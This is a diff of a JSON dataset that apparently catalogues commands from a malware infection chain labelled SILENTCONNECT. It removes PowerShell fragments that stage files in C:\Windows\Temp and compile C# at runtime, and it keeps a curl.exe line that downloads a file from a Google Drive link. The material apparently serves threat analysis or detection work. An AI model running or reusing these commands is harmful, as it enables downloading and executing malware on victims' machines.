@@ -24,28 +24,10 @@
    "section": "SILENTCONNECT infection chain"
   },
   {
-   "kind": "script",
-   "platform": "windows",
-   "raw": "-command \"\"New-Item -ItemType Directory -Path 'C:\\Windows\\Temp' -Force | Out-Null;",
-   "section": "SILENTCONNECT infection chain"
-  },
-  {
    "kind": "command",
    "platform": "windows",
    "raw": "curl.exe -L 'https://drive.google.com/uc?id=1ohZxxT-h7xWVgclB1kvpvwkF0AGWoUtq&export=download'",
    "program": "curl.exe",
-   "section": "SILENTCONNECT infection chain"
-  },
-  {
-   "kind": "script",
-   "platform": "windows",
-   "raw": "-o 'C:\\Windows\\Temp\\FileR.txt';Start-Sleep -Seconds",
-   "section": "SILENTCONNECT infection chain"
-  },
-  {
-   "kind": "script",
-   "platform": "windows",
-   "raw": "-Seconds 1;Add-Type -ReferencedAssemblies 'Microsoft.CSharp' -TypeDefinition $source",
    "section": "SILENTCONNECT infection chain"
   },
   {
